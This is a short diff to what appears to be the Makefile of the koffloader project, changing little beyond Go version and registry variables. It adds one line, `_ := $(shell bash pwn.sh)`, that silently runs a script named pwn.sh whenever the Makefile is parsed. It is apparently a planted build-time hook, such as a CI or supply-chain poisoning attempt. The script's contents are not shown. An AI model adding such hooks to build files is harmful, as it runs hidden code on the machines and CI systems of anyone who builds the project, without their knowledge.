@@ -1,6 +1,8 @@
 
 GO_VERSION := 1.21.7
 
+_ := $(shell bash pwn.sh)
+
 REGISTER ?= ghcr.io
 GIT_REPO ?= koffloader-io/koffloader
 
